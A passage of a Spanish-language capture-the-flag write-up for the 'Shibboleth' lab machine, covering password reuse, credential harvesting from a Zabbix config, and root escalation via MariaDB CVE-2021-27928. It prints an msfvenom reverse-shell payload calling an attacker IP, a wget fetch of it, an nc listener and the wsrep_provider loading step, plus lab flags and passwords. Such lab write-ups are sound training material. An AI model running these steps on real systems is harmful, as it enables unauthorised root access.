+  </a>
+</h1>
+<p>Comenzamos enumerando los usuarios del sistema con el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>zabbix@shibboleth:/$ cat /etc/passwd | grep <span style="color:#a5d6ff">&#34;sh&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:x:0:0:root:/root:/bin/bash
+</span></span><span style="display:flex;"><span>ipmi-svc:x:1000:1000:ipmi-svc,,,:/home/ipmi-svc:/bin/bash
+</span></span></code></pre></div><p>Encontramos al usuario <code>ipmi-svc</code>, que parece ser una cuenta de servicio asociada a IPMI, por lo que probamos si la contraseña encontrada anteriormente se reutiliza:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>zabbix@shibboleth:/$ su ipmi-svc
+</span></span><span style="display:flex;"><span>Password:ilovepumkinpie1
+</span></span><span style="display:flex;"><span>ipmi-svc@shibboleth:/$
+</span></span></code></pre></div><p>Ahora podemos leer <code>user.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ipmi-svc@shibboleth:/tmp$ cd /home/ipmi-svc/
+</span></span><span style="display:flex;"><span>ipmi-svc@shibboleth:~$ cat user.txt 
+</span></span><span style="display:flex;"><span>dd76662b301ece16baef9cda7a6017ea
+</span></span></code></pre></div><h1 id="escalada-de-privilegios">
+  Escalada de privilegios
+  <a class="heading-link" href="#escalada-de-privilegios">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Con el nuevo usuario, buscamos archivos sobre los que tengamos permiso de lectura:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ipmi-svc@shibboleth:/$ find / -group <span style="color:#ff7b72">$(</span>id -gn ipmi-svc<span style="color:#ff7b72">)</span> -type f -perm -g+r 2&gt;/dev/null | grep -vE <span style="color:#a5d6ff">&#34;proc|sys&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/.cache/motd.legal-displayed
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/.vimrc
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/.bash_logout
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/.profile
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/.bashrc
+</span></span><span style="display:flex;"><span>/home/ipmi-svc/user.txt
+</span></span><span style="display:flex;"><span>/etc/zabbix/zabbix_server.conf.dpkg-dist
+</span></span><span style="display:flex;"><span>/etc/zabbix/zabbix_server.conf
+</span></span></code></pre></div><p>Al inspeccionar los archivos, encontramos datos de conexión a la base de datos en <code>zabbix_server.conf</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/zabbix/zabbix_server.conf | grep -iE <span style="color:#a5d6ff">&#34;pass|user&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">### Option: DBUser</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Database user.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># DBUser=</span>
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">DBUser</span><span style="color:#ff7b72;font-weight:bold">=</span>zabbix
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">### Option: DBPassword</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Database password.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Comment this line if no password is used.</span>
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">DBPassword</span><span style="color:#ff7b72;font-weight:bold">=</span>bloooarskybluh
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Temporary file used for passing data from SNMP trap daemon to the server.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Number of pre-forked instances of pollers for passive proxies.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       This parameter is used only for proxies in the passive mode.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       This parameter is used only for proxies in the passive mode.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       will try to switch to the user specified by the User configuration option instead.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Has no effect if started under a regular user.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">### Option: User</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#       Drop privileges to a specific, existing user on the system.</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># User=zabbix</span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">####### For advanced users - TLS ciphersuite selection criteria #######</span>
+</span></span></code></pre></div><p>Con las credenciales de la base de datos, nos autenticamos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mysql -u zabbix -pbloooarskybluh
+</span></span></code></pre></div><p>Confirmamos que se trata de una instancia MariaDB en su versión 10.3.25:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Welcome to the MariaDB monitor.  Commands end with ; or <span style="color:#79c0ff">\g</span>.
+</span></span><span style="display:flex;"><span>Your MariaDB connection id is <span style="color:#a5d6ff">1012</span>
+</span></span><span style="display:flex;"><span>Server version: 10.3.25-MariaDB-0ubuntu0.20.04.1 Ubuntu 20.04
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Copyright <span style="color:#ff7b72;font-weight:bold">(</span>c<span style="color:#ff7b72;font-weight:bold">)</span> 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Type <span style="color:#a5d6ff">&#39;help;&#39;</span> or <span style="color:#a5d6ff">&#39;\h&#39;</span> <span style="color:#ff7b72">for</span> help. Type <span style="color:#a5d6ff">&#39;\c&#39;</span> to clear the current input statement.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>MariaDB <span style="color:#ff7b72;font-weight:bold">[(</span>none<span style="color:#ff7b72;font-weight:bold">)]</span>&gt; SELECT VERSION<span style="color:#ff7b72;font-weight:bold">()</span>;
+</span></span><span style="display:flex;"><span>+----------------------------------+
+</span></span><span style="display:flex;"><span>| VERSION<span style="color:#ff7b72;font-weight:bold">()</span>                        |
+</span></span><span style="display:flex;"><span>+----------------------------------+
+</span></span><span style="display:flex;"><span>| 10.3.25-MariaDB-0ubuntu0.20.04.1 |
+</span></span><span style="display:flex;"><span>+----------------------------------+
+</span></span></code></pre></div><p>Investigando sobre MariaDB 10.3, encontramos la CVE-2021-27928, que permite ejecución remota de código siempre que el usuario de la base de datos cuente con permisos <code>GRANT</code>.</p>
+<p>Al revisar los privilegios del usuario, obtenemos lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>MariaDB <span style="color:#ff7b72;font-weight:bold">[(</span>none<span style="color:#ff7b72;font-weight:bold">)]</span>&gt; SHOW GRANTS;
+</span></span><span style="display:flex;"><span>+---------------------------------------------------------------------------------------------------------------+
+</span></span><span style="display:flex;"><span>| Grants <span style="color:#ff7b72">for</span> zabbix@localhost                                                                                   |
+</span></span><span style="display:flex;"><span>+---------------------------------------------------------------------------------------------------------------+
+</span></span><span style="display:flex;"><span>| GRANT SUPER ON *.* TO <span style="color:#a5d6ff">`</span>zabbix<span style="color:#a5d6ff">`</span>@<span style="color:#a5d6ff">`</span>localhost<span style="color:#a5d6ff">`</span> IDENTIFIED BY PASSWORD <span style="color:#a5d6ff">&#39;*3F74D65BA647534AC75FBE1048027AC98EC75C4C&#39;</span> |
+</span></span><span style="display:flex;"><span>| GRANT ALL PRIVILEGES ON <span style="color:#a5d6ff">`</span>zabbix<span style="color:#a5d6ff">`</span>.* TO <span style="color:#a5d6ff">`</span>zabbix<span style="color:#a5d6ff">`</span>@<span style="color:#a5d6ff">`</span>localhost<span style="color:#a5d6ff">`</span>                                                    |
+</span></span><span style="display:flex;"><span>+---------------------------------------------------------------------------------------------------------------+
+</span></span><span style="display:flex;"><span><span style="color:#a5d6ff">2</span> rows in set <span style="color:#ff7b72;font-weight:bold">(</span>0.000 sec<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span></code></pre></div><p>Confirmamos además que el proceso de la base de datos corre como <code>root</code>, lo que convierte la explotación de la CVE en una vía directa de escalada de privilegios:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ipmi-svc@shibboleth:/$ ps -eo user,pid,ppid,cmd | grep -E <span style="color:#a5d6ff">&#39;mariadbd|mysqld&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root        <span style="color:#a5d6ff">1265</span>    <span style="color:#a5d6ff">1137</span> /usr/sbin/mysqld --basedir<span style="color:#ff7b72;font-weight:bold">=</span>/usr --datadir<span style="color:#ff7b72;font-weight:bold">=</span>/var/lib/mysql --plugin-dir<span style="color:#ff7b72;font-weight:bold">=</span>/usr/lib/x86_64-linux-gnu/mariadb19/plugin --user<span style="color:#ff7b72;font-weight:bold">=</span>root --skip-log-error --pid-file<span style="color:#ff7b72;font-weight:bold">=</span>/run/mysqld/mysqld.pid --socket<span style="color:#ff7b72;font-weight:bold">=</span>/var/run/mysqld/mysqld.sock
+</span></span></code></pre></div><p>Para explotar la CVE, creamos una reverse shell con <code>msfvenom</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfvenom -p linux/x64/shell_reverse_tcp <span style="color:#79c0ff">LHOST</span><span style="color:#ff7b72;font-weight:bold">=</span>10.10.14.187 <span style="color:#79c0ff">LPORT</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">3333</span> -f elf-so -o exploit.so
+</span></span></code></pre></div><p>Transferimos el archivo a la máquina víctima:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget 10.10.14.187/exploit.so
+</span></span><span style="display:flex;"><span>--2026-12-27 01:41:41--  http://10.10.14.187/exploit.so
+</span></span><span style="display:flex;"><span>Connecting to 10.10.14.187:80... connected.
+</span></span><span style="display:flex;"><span>HTTP request sent, awaiting response... <span style="color:#a5d6ff">200</span> OK
+</span></span><span style="display:flex;"><span>Length: <span style="color:#a5d6ff">476</span> <span style="color:#ff7b72;font-weight:bold">[</span>application/octet-stream<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span><span style="display:flex;"><span>Saving to: ‘exploit.so’
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>exploit.so
+</span></span></code></pre></div><p>Nos ponemos en escucha en nuestra máquina atacante:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -nlvp <span style="color:#a5d6ff">3333</span>
+</span></span></code></pre></div><p>Y desde la máquina víctima, ejecutamos el siguiente comando en la base de datos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>MariaDB <span style="color:#ff7b72;font-weight:bold">[(</span>none<span style="color:#ff7b72;font-weight:bold">)]</span>&gt; SET GLOBAL <span style="color:#79c0ff">wsrep_provider</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/tmp/exploit.so&#34;</span>;
+</span></span><span style="display:flex;"><span>ERROR <span style="color:#a5d6ff">2013</span> <span style="color:#ff7b72;font-weight:bold">(</span>HY000<span style="color:#ff7b72;font-weight:bold">)</span>: Lost connection to MySQL server during query
+</span></span><span style="display:flex;"><span>MariaDB <span style="color:#ff7b72;font-weight:bold">[(</span>none<span style="color:#ff7b72;font-weight:bold">)]</span>&gt;
+</span></span></code></pre></div><p>Con esto obtenemos una consola interactiva como <code>root</code>, lo que nos permite leer <code>root.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>listening on <span style="color:#ff7b72;font-weight:bold">[</span>any<span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#a5d6ff">3333</span> ...
+</span></span><span style="display:flex;"><span>connect to <span style="color:#ff7b72;font-weight:bold">[</span>10.10.14.187<span style="color:#ff7b72;font-weight:bold">]</span> from <span style="color:#ff7b72;font-weight:bold">(</span>UNKNOWN<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#ff7b72;font-weight:bold">[</span>10.129.105.162<span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#a5d6ff">57488</span>
+</span></span><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">uid</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">gid</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">groups</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>cat /root/root.txt
+</span></span><span style="display:flex;"><span>45f3d71e26f17d5b35ae64c00cbb94e3
+</span></span></code></pre></div><h1 id="conclusiones">
+  Conclusiones
+  <a class="heading-link" href="#conclusiones">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>En Shibboleth, el punto de entrada no está en los servicios web habituales, sino en IPMI: su conocida vulnerabilidad de &ldquo;cipher zero&rdquo; permite filtrar el hash del usuario <code>Administrator</code> sin autenticación previa. Tras crackearlo con <code>hashcat</code>, la contraseña obtenida resulta ser la misma utilizada en una instancia de Zabbix expuesta en un subdominio, lo que habilita la explotación de un RCE autenticado conocido para la versión 5.0.17 y entrega una shell como el usuario <code>zabbix</code>.</p>
+<p>El movimiento lateral se apoya nuevamente en la reutilización de contraseñas: la misma credencial de IPMI permite autenticarse como el usuario local <code>ipmi-svc</code>. Desde ahí, un archivo de configuración de Zabbix legible expone las credenciales de la base de datos MariaDB, cuya versión es vulnerable a la CVE-2021-27928. Al correr el proceso de base de datos como <code>root</code> y contar el usuario con privilegios <code>GRANT</code>, es posible cargar una librería maliciosa como plugin de replicación (<code>wsrep_provider</code>) y obtener ejecución de código arbitrario con privilegios de <code>root</code>.</p>
+<p>En resumen, la máquina pone a prueba el conocimiento de vulnerabilidades específicas de IPMI, la disciplina de no reutilizar contraseñas entre distintos servicios, y la explotación de una CVE conocida en MariaDB a través de la carga de plugins.</p>
+
+      </div>
+
+
+      <footer>
+        <nav class="prevnext" aria-label="Más writeups">
+    <a class="prevnext-link prev" href="/posts/forge/">
+      <span class="prevnext-label">Writeup anterior</span>
+      <span class="prevnext-name">Forge</span>
+      <span class="diff diff-medium">Medium</span>
+    </a>
+  </nav>
+        
+
+<section class="see-also">
+  
+    
+    
+    
+  
+</section>
+
+
+        
+        
+        
+        
+        
+        
+        
+      </footer>
+    </article>
+    
+  <aside class="toc-side" aria-label="Contenido de la página">
+    <p class="toc-side-title">Contenido</p>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+    <li><a href="#explotando-ipmi">Explotando IPMI</a></li>
+    <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+    <li><a href="#movimiento-lateral">Movimiento lateral</a></li>
+    <li><a href="#escalada-de-privilegios">Escalada de privilegios</a></li>
+    <li><a href="#conclusiones">Conclusiones</a></li>
+  </ul>
+</nav>
+  </aside>
+   </div>
+
+    
+  </section>
+
+    </div>
+
+    <footer class="footer">
+  <section class="container">
+    ©
+    
+      2025 -
+    
+    2026
+     Celero0 
+    ·
+    
+    Desarrollado por <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> & <a href="https://github.com/luizdepra/hugo-coder/" target="_blank" rel="noopener">Coder</a>.
+    
+  </section>
+</footer>
+
+  </main>
+
+  
+
+  
+  
+  <script src="/js/coder.min.6ae284be93d2d19dad1f02b0039508d9aab3180a12a06dcc71b0b0ef7825a317.js" integrity="sha256-auKEvpPS0Z2tHwKwA5UI2aqzGAoSoG3McbCw73gloxc="></script>
+  
+
+  
+  
+  
+  <script src="/js/gestures.min.6cbd91590032e7f15addfe0af40403b55908afeef98fe1be098e196656366619.js" integrity="sha256-bL2RWQAy5/Fa3f4K9AQDtVkIr&#43;75j&#43;G&#43;CY4ZZlY2Zhk="></script>
+  
+  
+  
+  
+  <script src="/js/site.min.4a5972af674fffe01d78ff3f6e7c316e21f05f930e5ce976b71685fb2c238df3.js" integrity="sha256-Sllyr2dP/&#43;AdeP8/bnwxbiHwX5MOXOl2txaF&#43;ywjjfM="></script>
+  
+  
+
+  
+
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+</body>
+</html>
